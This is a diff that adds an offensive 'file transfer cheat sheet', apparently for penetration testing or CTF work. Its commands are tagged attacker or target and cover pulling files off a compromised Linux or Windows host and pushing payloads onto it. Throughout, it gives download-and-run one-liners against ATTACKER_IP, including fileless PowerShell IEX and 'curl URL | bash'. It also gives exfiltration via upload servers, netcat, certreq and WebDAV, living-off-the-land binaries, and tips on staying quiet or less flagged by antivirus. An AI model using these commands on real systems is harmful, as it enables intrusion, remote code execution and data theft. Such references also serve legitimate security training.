@@ -1,0 +1,210 @@
+==================================================================
+FILE TRANSFER CHEAT SHEET
+Every command is tagged [ATTACKER] or [TARGET] so you know which
+box it runs on. Replace <IP>, <PORT>, <file> with your real values.
+==================================================================
+
+
+##################################################################
+# LINUX
+##################################################################
+
+--- Method: Python HTTP server (simplest download) -------------
+[ATTACKER] python3 -m http.server 8000
+[TARGET]   wget http://<ATTACKER_IP>:8000/<file>
+[TARGET]   curl -O http://<ATTACKER_IP>:8000/<file>
+Note: Works with python2.7 too -> python2.7 -m SimpleHTTPServer
+      PHP alt: php -S 0.0.0.0:8000
+      Ruby alt: ruby -run -ehttpd . -p8000
+
+--- Method: Python upload server (pull files FROM target) -------
+[ATTACKER] python3 -m uploadserver 8000
+[TARGET]   curl -X POST http://<ATTACKER_IP>:8000/upload -F "files=@<file>"
+Note: pip install uploadserver first. Add --server-certificate for HTTPS.
+
+--- Method: Netcat / Ncat raw socket (no HTTP at all) ------------
+[ATTACKER] nc -lvnp 4444 > received_file          (attacker receives)
+[TARGET]   nc <ATTACKER_IP> 4444 < file_to_send
+
+[TARGET]   nc -lvnp 4444 > received_file           (target receives instead,
+[ATTACKER] nc <TARGET_IP> 4444 < file_to_send       e.g. inbound to target is open)
+Note: with ncat, add --send-only on sender and --recv-only on receiver
+      or the socket hangs open and never closes cleanly.
+
+--- Method: SCP / SFTP (encrypted, needs SSH access) -------------
+[ATTACKER] scp <file> user@<TARGET_IP>:/path/              (push to target)
+[ATTACKER] scp user@<TARGET_IP>:/path/<file> .              (pull from target)
+Note: add -i key.pem if using a key. Best option whenever SSH is open --
+      it's encrypted for free and rarely flagged as malicious.
+
+--- Method: Bash /dev/tcp (zero extra tools needed) --------------
+[TARGET]   exec 3<>/dev/tcp/<ATTACKER_IP>/80
+[TARGET]   echo -e "GET /<file> HTTP/1.1\n\n" >&3
+[TARGET]   cat <&3 > <file>
+Note: needs Bash compiled with --enable-net-redirections (true on most
+      modern distros). Use when wget/curl/nc are all missing.
+
+--- Method: OpenSSL "nc style" (GTFOBins classic) -----------------
+[ATTACKER] openssl req -newkey rsa:2048 -nodes -keyout key.pem -x509 -days 365 -out cert.pem
+[ATTACKER] openssl s_server -quiet -accept 80 -cert cert.pem -key key.pem < <file>
+[TARGET]   openssl s_client -connect <ATTACKER_IP>:80 -quiet > <file>
+Note: openssl is almost always already installed -- good fallback when
+      nc/ncat are blocked or missing.
+
+--- Method: rsync (good for directories / large transfers) -------
+[ATTACKER] rsync -avz <file_or_dir> user@<TARGET_IP>:/path/
+[TARGET]   rsync -avz user@<ATTACKER_IP>:/path/<file> .
+Note: resumable and bandwidth-efficient -- best choice for big files
+      over a flaky connection.
+
+--- Method: SSH pipe (no scp binary needed, only ssh) -------------
+[ATTACKER] ssh user@<TARGET_IP> 'cat > /path/<file>' < <file>     (push)
+[ATTACKER] ssh user@<TARGET_IP> 'cat /path/<file>' > <file>       (pull)
+Note: handy when scp is missing/disabled but the ssh client works.
+
+--- Method: Base64 paste (no network path at all) -----------------
+[ATTACKER] base64 -w0 <file>; echo          (copy the printed string)
+[TARGET]   echo -n '<pasted_base64>' | base64 -d > <file>
+Note: verify with md5sum on both ends. Paste-shell limits apply --
+      fine for keys/scripts, bad for binaries.
+
+--- Method: Python one-liner upload (if only Python exists) -------
+[TARGET]   python3 -c 'import requests;requests.post("http://<ATTACKER_IP>:8000/upload",files={"files":open("<file>","rb")})'
+Note: needs the requests module and the uploadserver listener above.
+
+
+##################################################################
+# WINDOWS
+##################################################################
+
+--- Method: PowerShell direct download --------------------------
+[TARGET]   Invoke-WebRequest -Uri http://<ATTACKER_IP>:8000/<file> -OutFile <file>
+[TARGET]   iwr -Uri http://<ATTACKER_IP>:8000/<file> -OutFile <file>      (short alias)
+Note: if you get "IE engine is not available", add -UseBasicParsing.
+
+--- Method: PowerShell Net.WebClient (classic, fileless option) ---
+[TARGET]   (New-Object Net.WebClient).DownloadFile('http://<ATTACKER_IP>:8000/<file>','C:\Users\Public\<file>')
+[TARGET]   IEX (New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>:8000/script.ps1')
+Note: DownloadString + IEX = fileless, runs entirely in memory,
+      nothing written to disk as a discrete file.
+
+--- Method: PowerShell upload (PSUpload.ps1 helper) ---------------
+[ATTACKER] python3 -m uploadserver 8000
+[TARGET]   IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/juliourena/plaintext/master/Powershell/PSUpload.ps1')
+[TARGET]   Invoke-FileUpload -Uri http://<ATTACKER_IP>:8000/upload -File C:\path\to\<file>
+Note: PowerShell has no built-in upload cmdlet -- this script is the
+      standard community workaround.
+
+--- Method: Certutil (LOLBin, works without PowerShell) -----------
+[TARGET]   certutil -urlcache -f http://<ATTACKER_IP>:8000/<file> <file>
+[TARGET]   certutil -encode <file> encoded.txt      (base64 encode)
+[TARGET]   certutil -decode encoded.txt <file>      (base64 decode)
+Note: flagged by AMSI/Defender on modern builds -- treat as detectable,
+      not stealthy. Still useful when PowerShell itself is blocked.
+
+--- Method: Bitsadmin / BITS (background, throttled, quieter logs) -
+[TARGET]   bitsadmin /transfer job /download /priority high http://<ATTACKER_IP>:8000/<file> C:\Windows\Temp\<file>
+[TARGET]   Import-Module bitstransfer; Start-BitsTransfer -Source "http://<ATTACKER_IP>:8000/<file>" -Destination "C:\Windows\Temp\<file>"
+Note: runs as a background job, generates less obvious console noise
+      than a direct download.
+
+--- Method: CertReq.exe (LOLBin upload, no PowerShell) -------------
+[ATTACKER] nc -lvnp 8000
+[TARGET]   certreq.exe -Post -config http://<ATTACKER_IP>:8000/ C:\path\to\<file>
+Note: file contents land in the raw POST body on your nc listener --
+      copy them out manually.
+
+--- Method: cscript (JScript/VBScript, no PowerShell touched) -----
+[TARGET]   cscript.exe /nologo wget.js http://<ATTACKER_IP>:8000/<file> <file>
+Note: wget.js/wget.vbs are small helper scripts wrapping WinHttp.WinHttpRequest
+      or Microsoft.XMLHTTP -- useful if PowerShell specifically is locked down.
+
+--- Method: SMB share (Impacket) -----------------------------------
+[ATTACKER] sudo impacket-smbserver share -smb2support /tmp/smbshare
+                                                        (anonymous, no auth)
+[TARGET]   copy \\<ATTACKER_IP>\share\<file> C:\Windows\Temp\
+
+[ATTACKER] sudo impacket-smbserver share -smb2support /tmp/smbshare -user test -password test
+                                                        (auth required version)
+[TARGET]   net use n: \\<ATTACKER_IP>\share /user:test test
+[TARGET]   copy n:\<file>
+Note: modern Windows blocks unauthenticated guest SMB by default --
+      use the auth'd version if the plain copy fails.
+
+--- Method: WebDAV (SMB-over-HTTP, bypasses blocked TCP/445) -------
+[ATTACKER] sudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp --auth=anonymous
+[TARGET]   dir \\<ATTACKER_IP>\DavWWWRoot
+[TARGET]   copy C:\path\to\<file> \\<ATTACKER_IP>\DavWWWRoot\     (upload)
+[TARGET]   net use z: http://<ATTACKER_IP>/                       (map as drive)
+Note: DavWWWRoot is a special keyword Windows recognizes -- no folder
+      is actually named that. Great fallback when outbound SMB is dead
+      but outbound HTTP is wide open.
+
+--- Method: FTP (scripted, non-interactive) ------------------------
+[ATTACKER] sudo python3 -m pyftpdlib --port 21 --write
+[TARGET]   echo open <ATTACKER_IP> 21 > ftp.txt
+[TARGET]   echo USER anonymous >> ftp.txt
+[TARGET]   echo binary >> ftp.txt
+[TARGET]   echo GET <file> >> ftp.txt
+[TARGET]   echo bye >> ftp.txt
+[TARGET]   ftp -v -n -s:ftp.txt
+Note: works from a shell that can't run interactive commands --
+      the whole FTP session is scripted into a text file first.
+
+--- Method: Base64 paste (PowerShell, no network) -------------------
+[ATTACKER] base64 -w0 <file>; echo
+[TARGET]   [IO.File]::WriteAllBytes("C:\Users\Public\<file>", [Convert]::FromBase64String("<pasted_b64>"))
+Note: cmd.exe caps a pasted string at 8,191 characters -- fine for
+      keys/small scripts, not for binaries.
+
+--- Method: PS Remoting / WinRM (already-admin on both hosts) ------
+[TARGET]   $Session = New-PSSession -ComputerName <OTHER_HOST>
+[TARGET]   Copy-Item -Path C:\<file> -ToSession $Session -Destination C:\Users\Administrator\Desktop\
+[TARGET]   Copy-Item -Path C:\remote\<file> -Destination C:\local\ -FromSession $Session
+Note: needs TCP/5985 (HTTP) or 5986 (HTTPS) open and admin/Remote
+      Management Users rights on both ends.
+
+--- Method: RDP drive redirection -----------------------------------
+[ATTACKER] xfreerdp /v:<TARGET_IP> /u:<user> /p:'<pass>' /drive:linux,/local/path
+Note: inside the RDP session the shared folder appears at
+      \\tsclient\linux. Simple copy/paste into the session also works.
+
+
+##################################################################
+# QUICK PICKER -- "I have X, I need Y"
+##################################################################
+
+Only a copy/paste shell, no network at all
+  -> base64 -w0 (Linux) / [Convert]::ToBase64String (Windows)
+
+HTTP allowed outbound, need a file down
+  -> wget / curl (Linux)  |  Invoke-WebRequest / Net.WebClient (Windows)
+
+Need it to run in memory, nothing written to disk
+  -> curl URL | bash (Linux)  |  IEX (New-Object Net.WebClient).DownloadString(URL) (Windows)
+
+Only outbound TCP/445 (SMB) survives the firewall
+  -> impacket-smbserver + net use / copy \\ip\share\file
+
+SMB blocked outbound but HTTP isn't
+  -> wsgidav WebDAV server + copy \\ip\DavWWWRoot\
+
+PowerShell itself is blocked by App Control
+  -> certutil.exe / bitsadmin / cscript.exe wget.vbs
+
+No wget/curl/nc installed, nothing at all
+  -> exec 3<>/dev/tcp/ip/port  (Bash, needs no external binary)
+
+SSH is open
+  -> scp / rsync / ssh pipe -- encrypted for free, least suspicious
+
+Need a blind, listener-only exfil path
+  -> nc -lvnp PORT > file   /   ncat --recv-only
+
+Quick sanity check: does AV even inspect file transfers here?
+  -> echo 'X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*' > eicar.txt
+     (standard, harmless AV test string -- not a real virus)
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
